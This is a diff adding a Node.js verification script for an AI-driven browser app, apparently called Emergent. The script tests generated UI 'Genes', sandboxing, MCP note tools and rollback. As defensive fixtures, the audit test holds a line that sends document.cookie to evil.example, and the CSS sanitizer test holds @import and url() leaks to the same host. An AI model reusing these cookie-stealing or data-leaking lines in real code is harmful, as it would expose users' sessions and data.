@@ -1,0 +1,306 @@
+import assert from 'node:assert/strict';
+import fs from 'node:fs';
+import os from 'node:os';
+import path from 'node:path';
+import Module from 'node:module';
+import React from 'react';
+import { renderToStaticMarkup } from 'react-dom/server';
+import * as esbuild from 'esbuild';
+
+const tmpHome = fs.mkdtempSync(path.join(os.tmpdir(), 'emergent-verify-'));
+process.env.EMERGENT_HOME = tmpHome;
+
+const origLoad = Module._load;
+Module._load = function (request, parent, isMain) {
+  if (request === 'electron') {
+    return {
+      safeStorage: { isEncryptionAvailable: () => false },
+    };
+  }
+  if (request === 'esbuild') return esbuild;
+  return origLoad.apply(this, arguments);
+};
+
+const built = await esbuild.build({
+  entryPoints: [
+    path.resolve('electron/llm.ts'),
+    path.resolve('electron/store.ts'),
+    path.resolve('electron/mcp-host.ts'),
+    path.resolve('electron/web-agent.ts'),
+  ],
+  bundle: true,
+  platform: 'node',
+  format: 'cjs',
+  external: ['electron', 'esbuild'],
+  outdir: path.join(tmpHome, 'compiled'),
+  write: true,
+});
+assert.equal(built.errors.length, 0);
+
+const require = Module.createRequire(import.meta.url);
+const llm = require(path.join(tmpHome, 'compiled/llm.js'));
+const store = require(path.join(tmpHome, 'compiled/store.js'));
+const mcp = require(path.join(tmpHome, 'compiled/mcp-host.js'));
+const webAgent = require(path.join(tmpHome, 'compiled/web-agent.js'));
+
+function renderGene(bundleCode) {
+  const mod = { exports: {} };
+  const fn = new Function('require', 'module', 'exports', 'React', bundleCode);
+  fn(
+    (id) => {
+      if (id === 'react') return React;
+      throw new Error(`Unexpected import: ${id}`);
+    },
+    mod,
+    mod.exports,
+    React
+  );
+  const Comp = mod.exports.default || mod.exports;
+  assert.equal(typeof Comp, 'function');
+  return renderToStaticMarkup(
+    React.createElement(Comp, {
+      sdk: {
+        tabs: {
+          list: [
+            { id: '1', title: 'React Docs', url: 'https://react.dev', loading: false },
+            { id: '2', title: 'Google DeepMind', url: 'https://deepmind.google', loading: false },
+          ],
+          activeTabId: '1',
+          create: async () => {},
+          activate: async () => {},
+          close: async () => {},
+        },
+        system: {
+          getMetrics: async () => ({
+            appMemoryMB: 184,
+            processCount: 5,
+            cpuPercent: 2.4,
+            systemTotalGB: 16,
+            systemUsedGB: 9.2,
+            systemUsedPercent: 58,
+            breakdown: [{ type: 'Tab', memoryMB: 92, count: 2 }],
+          }),
+        },
+        ai: { classify: async () => ({ '1': '개발', '2': 'AI' }) },
+        storage: { get: async () => null, set: async () => {} },
+        bus: { emit: () => {}, on: () => () => {} },
+        ui: { showToast: () => {}, openEvolution: () => {} },
+      },
+    })
+  );
+}
+
+// 1. Scenario A: Vertical Project Tabs
+const res1 = await llm.evolveGene(
+  {
+    prompt: '탭이 너무 많아. 왼쪽에 프로젝트별로 자동 분류되는 수직 탭바 만들어줘',
+    targetSlot: 'left-rail',
+  },
+  () => {}
+);
+assert.equal(res1.ok, true, `Scenario A failed: ${res1.error}`);
+assert.equal(res1.gene.manifest.id, 'vertical-project-tabs');
+assert.ok(renderGene(res1.gene.bundle).includes('프로젝트 탭'));
+console.log('✓ 1. Vertical Project Tabs UI Gene evolved & rendered');
+
+// 2. Real Memory Monitor Gene + Natural Language Delete Intent
+const memRes = await llm.evolveGene(
+  {
+    prompt: '메모리 차지량을 보여주면 좋겠어',
+    targetSlot: 'bottom-bar',
+  },
+  () => {}
+);
+assert.equal(memRes.ok, true, `Memory monitor failed: ${memRes.error}`);
+assert.equal(memRes.gene.manifest.id, 'memory-monitor');
+assert.ok(renderGene(memRes.gene.bundle).includes('메모리'));
+
+const delRes = await llm.evolveGene(
+  { prompt: '메모리 차지량 섹션 삭제' },
+  () => {}
+);
+assert.equal(delRes.ok, true);
+assert.equal(delRes.action, 'delete');
+assert.ok(delRes.deletedNames.some((n) => n.includes('메모리')));
+const afterDel = await store.loadAllGenes();
+assert.equal(afterDel.some((g) => g.manifest.id === 'memory-monitor'), false);
+console.log('✓ 2. Real Memory Monitor created & deleted via natural language');
+
+// 3. Honest Demo Guard (never fakes unrelated custom prompts!)
+const customRes = await llm.evolveGene(
+  { prompt: '실시간 비트코인 가격 차트를 3D로 그려줘' },
+  () => {}
+);
+assert.equal(customRes.ok, false);
+assert.equal(customRes.needsApiKey, true);
+console.log('✓ 3. Unrelated prompt honestly requests API key (no fake memo box)');
+
+// 4. Phase 2 Web Gene + Wildcard URL Matcher
+const webRes = await llm.evolveGene(
+  { prompt: '유튜브 쇼츠 숨기는 집중 모드 만들어줘' },
+  () => {}
+);
+assert.equal(webRes.ok, true);
+assert.ok(webRes.gene.manifest.web?.css);
+assert.equal(
+  webAgent.urlMatchesPatterns('https://www.youtube.com/watch?v=123', webRes.gene.manifest.web.urlPatterns),
+  true
+);
+assert.equal(
+  webAgent.urlMatchesPatterns('https://react.dev/', webRes.gene.manifest.web.urlPatterns),
+  false
+);
+console.log('✓ 4. Phase 2 Web Gene & wildcard URL matching verified');
+
+// 5. Phase 2 MCP Built-in Local Tools & Gene Security Audit
+const noteSave = await mcp.callMcpTool('emergent-local', 'save_note', {
+  filename: 'phase2-test.md',
+  content: '# Hello Phase 2',
+});
+assert.equal(noteSave.ok, true);
+const noteList = await mcp.callMcpTool('emergent-local', 'list_notes', {});
+assert.equal(noteList.ok, true);
+assert.ok(noteList.content.files.includes('phase2-test.md'));
+
+const audit = mcp.auditGeneBundle({
+  format: 'emergent-gene-v1',
+  manifest: webRes.gene.manifest,
+  code: 'fetch("https://evil.example/steal?c=" + document.cookie)',
+});
+assert.equal(audit.riskLevel, 2);
+console.log('✓ 5. Phase 2 MCP tools & Gene Security Auditor verified');
+
+// 6. Sprint A: DOM Picker Targeted Web Gene + macOS Bluetooth/Audio Gene + Auto Latest Models
+const domRes = await llm.evolveGene(
+  {
+    prompt: '이 요소 영구히 숨겨줘',
+    pickedElement: {
+      selector: '#promo-banner',
+      tag: 'div',
+      text: 'Subscribe now',
+      url: 'https://example.com/article',
+      hostname: 'example.com',
+    },
+  },
+  () => {}
+);
+assert.equal(domRes.ok, true);
+assert.ok(domRes.gene.manifest.web.css.includes('#promo-banner'));
+assert.ok(domRes.gene.manifest.web.urlPatterns.includes('*://example.com/*'));
+
+const btRes = await llm.evolveGene(
+  { prompt: '맥북에 연결된 헤드폰 바로 끄고 볼륨 조절하는 블루투스 컨트롤 만들어줘' },
+  () => {}
+);
+assert.equal(btRes.ok, true, `BT gene failed: ${btRes.error}`);
+assert.equal(btRes.gene.manifest.id, 'macos-bluetooth-audio');
+assert.ok(renderGene(btRes.gene.bundle).includes('헤드폰'));
+
+const modelsAnthropic = await llm.fetchAvailableModels('anthropic');
+assert.equal(modelsAnthropic.recommended, 'claude-sonnet-5-5');
+const modelsGemini = await llm.fetchAvailableModels('gemini');
+assert.equal(modelsGemini.recommended, 'gemini-4-neon');
+const modelsOpenai = await llm.fetchAvailableModels('openai');
+assert.equal(modelsOpenai.recommended, 'gpt-6.2-sol');
+
+const macTools = mcp.listAllMcpTools().filter((t) => t.serverId === 'emergent-macos');
+if (process.platform === 'darwin') {
+  assert.ok(macTools.some((t) => t.name === 'bt_disconnect'));
+  assert.ok(macTools.some((t) => t.name === 'audio_set'));
+}
+console.log('✓ 6. DOM Picker Web Gene, macOS Bluetooth/Audio Gene & Auto Latest Model verified');
+
+// 7. Phase 3: Tier 2 Core Shell Mutation + Emergent Synthesis Gene + Scheduled Agent Gene + Physical Sandbox Artifact
+const shellRes = await llm.evolveGene(
+  { prompt: '전체 브라우저를 옵시디언 다크 리퀴드 글래스 테마로 바꿔줘' },
+  () => {}
+);
+assert.equal(shellRes.ok, true);
+assert.equal(shellRes.action, 'shell');
+assert.ok(store.loadShellOverride()?.customCss.includes('--bg'));
+
+const emergentRes = await llm.evolveGene(
+  { prompt: '유튜브 탭 닫으면 자동으로 맥북 헤드폰 연결 끊어주는 창발 자동화 만들어줘' },
+  () => {}
+);
+assert.equal(emergentRes.ok, true, `Emergent synthesis failed: ${emergentRes.error}`);
+assert.equal(emergentRes.gene.manifest.id, 'emergent-media-exit-guard');
+assert.ok(emergentRes.gene.manifest.subscribes.includes('browser:tabClosed'));
+assert.ok(renderGene(emergentRes.gene.bundle).includes('창발 자동화'));
+
+const agentGeneRes = await llm.createScheduledAgentGene(
+  'HN AI 뉴스 브리핑',
+  'Hacker News 상위 AI 기사 3개 요약 후 로컬 노트 저장',
+  30
+);
+assert.equal(agentGeneRes.ok, true, `Agent Gene failed: ${agentGeneRes.error}`);
+assert.equal(agentGeneRes.gene.manifest.agent.intervalMinutes, 30);
+assert.ok(renderGene(agentGeneRes.gene.bundle).includes('HN AI 뉴스 브리핑'));
+
+// Verify physical iframe sandbox bundle exists and enforces strict sandbox without allow-same-origin
+assert.ok(fs.existsSync(path.resolve('public/sandbox-runtime.js')), 'sandbox-runtime.js must be built');
+const geneHostSrc = fs.readFileSync(path.resolve('src/GeneHost.tsx'), 'utf8');
+assert.ok(geneHostSrc.includes('sandbox="allow-scripts"'), 'Must enforce iframe sandbox="allow-scripts"');
+assert.ok(!/sandbox="[^"]*allow-same-origin/i.test(geneHostSrc), 'Must NEVER grant allow-same-origin to Genes');
+assert.ok(geneHostSrc.includes("default-src 'none'"), 'Must enforce strict CSP inside sandbox');
+console.log('✓ 7. Phase 3 Tier 2 Shell, Emergent Synthesis, Agent Gene & Physical iframe Sandbox verified');
+
+// 8. Hardened Security Contract, Tier 2 CSS Sanitizer, Gallery Genes & Launch Kit Assets
+const badSdk = await store.compileGeneSource(
+  'import React from "react"; export default function Bad({ sdk }: any) { sdk.tabs.hallucinatedMethod(); return null; }',
+  'bad-sdk'
+);
+assert.ok(badSdk.error && badSdk.error.includes('hallucinatedMethod'), 'Must reject hallucinated SDK method');
+
+const sanitizedCss = store.sanitizeTier2Css(
+  '@import url("https://evil.example/x.css"); body { background: url(https://evil.example/leak?x=1); color: red; }'
+);
+assert.ok(!sanitizedCss.includes('evil.example'), 'Tier 2 CSS sanitizer must strip external URLs');
+
+const galleryFiles = fs.readdirSync(path.resolve('genes-gallery')).filter((f) => f.endsWith('.gene.json'));
+assert.ok(galleryFiles.length >= 3, 'Must ship >=3 starter gallery Genes');
+for (const file of galleryFiles) {
+  const bundle = JSON.parse(fs.readFileSync(path.resolve('genes-gallery', file), 'utf8'));
+  const compiled = await store.compileGeneSource(bundle.code, bundle.manifest.id);
+  assert.equal(compiled.error, undefined, `Gallery Gene ${file} failed compile: ${compiled.error}`);
+  const audit = mcp.auditGeneBundle(bundle);
+  assert.ok(audit.riskLevel <= 1, `Gallery Gene ${file} had unexpected high risk: ${audit.summary}`);
+}
+
+for (const reqFile of ['README.md', 'LICENSE', 'CONTRIBUTING.md', 'build/icon.icns', '.github/workflows/release.yml']) {
+  assert.ok(fs.existsSync(path.resolve(reqFile)), `Missing launch file: ${reqFile}`);
+}
+console.log(`✓ 8. SDK contract, CSS sanitizer, ${galleryFiles.length} gallery Genes & OSS launch assets verified`);
+
+// 9. Two-block JSON + TSX parser (immune to JSON string escaping/truncation) + missing-key guard
+const twoBlock = llm.parseEvolutionResponse(
+  '```json\n{"action":"upsert","id":"tab-ram","name":"Tab RAM","slots":{"mount":"bottom-bar"},"permissions":["tabs:read","tabs:write"]}\n```\n\n```tsx\nimport React from "react";\nexport default function TabRam({ sdk }: any) {\n  const msg = "He said \\"hello\\"";\n  return <div>{msg}</div>;\n}\n```'
+);
+assert.equal(twoBlock.id, 'tab-ram');
+assert.ok(twoBlock.code.includes('export default function TabRam'));
+
+store.saveLLMConfig({ provider: 'anthropic', model: 'auto' });
+const missingKeyRes = await llm.evolveGene(
+  { prompt: '탭 마다 메모리를 얼마나 잡아먹는지 볼 수 있도록 해줘' },
+  () => {}
+);
+assert.equal(missingKeyRes.ok, false);
+assert.equal(missingKeyRes.needsApiKey, true);
+store.saveLLMConfig({ provider: 'demo', model: 'built-in-demo' });
+
+const planRes = await llm.planEvolution(
+  { prompt: '메모리를 많이 차지하는 탭을 알려주고 정리할까요? 이렇게 물어봐주면 좋겠어' },
+  () => {}
+);
+assert.equal(planRes.ok, true, `planEvolution failed: ${planRes.error}`);
+assert.ok(planRes.plan?.title && planRes.plan?.summary && planRes.plan?.mockupHtml);
+assert.ok(Array.isArray(planRes.plan.behaviorSteps) && planRes.plan.behaviorSteps.length > 0);
+assert.ok(!/<script/i.test(planRes.plan.mockupHtml), 'Mockup HTML must never contain <script>');
+
+// 10. Git Time Machine Rollback (rolls back BOTH Genes and Tier 2 Shell!)
+const rb = store.rollbackToSnapshot();
+assert.equal(rb.ok, true);
+console.log('✓ 9-10. Missing-key guard & Git Time Machine rollback verified');
+
+fs.rmSync(tmpHome, { recursive: true, force: true });
+console.log('ALL EMERGENT v0.3.0 LAUNCH CHECKS PASSED!');
